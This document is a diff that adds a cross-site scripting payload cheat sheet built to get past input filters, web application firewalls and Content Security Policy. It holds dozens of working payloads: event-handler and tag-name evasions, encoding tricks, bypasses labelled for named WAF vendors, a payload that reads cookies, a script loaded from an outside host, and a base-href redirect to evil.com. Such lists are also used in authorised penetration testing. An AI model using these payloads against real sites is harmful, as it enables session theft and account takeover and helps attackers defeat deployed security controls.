@@ -1,0 +1,64 @@
+# XSS - Filter/WAF/CSP Bypass Payloads
+# Event handler alternatives (when onerror/onclick blocked)
+<details open ontoggle=alert(1)>
+<marquee onstart=alert(1)>
+<select autofocus onfocus=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<body onload=alert(1)>
+<svg onload=alert(1)>
+<object data="javascript:alert(1)">
+<embed src="javascript:alert(1)">
+<keygen autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<input autofocus onfocus=alert(1)>
+<div onmouseover=alert(1)>
+<div ondrag=alert(1) x style="width:100px;height:100px">
+<div ondrop=alert(1) x style="width:100px;height:100px" droppable=true>
+<p oncopy=alert(1)>test
+<p onpaste=alert(1)>test
+<body onanimationstart=alert(1)>
+<body ontransitionend=alert(1)>
+<xss onafterscriptexecute=alert(1)>
+
+# Tag name evasion
+<ScRiPt>alert(1)</ScRiPt>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<scr\x00ipt>alert(1)</scr\x00ipt>
+<%73cript>alert(1)</script>
+
+# Attribute evasion
+<img src=x onerror=&#97;lert(1)>
+<img src=x onerror=&#x61;lert(1)>
+<img src=x onerror=alert(1)>
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+
+# Parenthesis evasion (when ( ) blocked)
+<img src=x onerror=alert`1`>
+<script>alert`1`</script>
+<script>setTimeout`alert\x281\x29`</script>
+<script>throw onerror=eval,1,`=alert\x281\x29`</script>
+
+# Length-restricted payloads
+<script src=//xss.pw/j></script>
+<q/oncut=eval(name)>
+<svg/onload=eval(name)>
+
+# WAF-specific bypasses
+# Cloudflare
+"><svg/onload=alert(1)>
+"><img src=x onerror=prompt(1)>
+
+# Imperva
+<script>window['al'+'ert'](document['cook'+'ie'])</script>
+
+# Akamai
+"><img src=x onerror=alert(1)>
+
+# F5 BIG-IP
+<SCRIPT>alert(1)</SCRIPT>
+
+# CSP Bypass
+# JSONP endpoint: <script src="/api/jsonp?callback=alert(1)">
+# AngularJS CSP bypass: <div ng-app ng-csp><div ng-click=$event.view.alert(1)>
+# Base-uri missing: <base href="https://evil.com/">
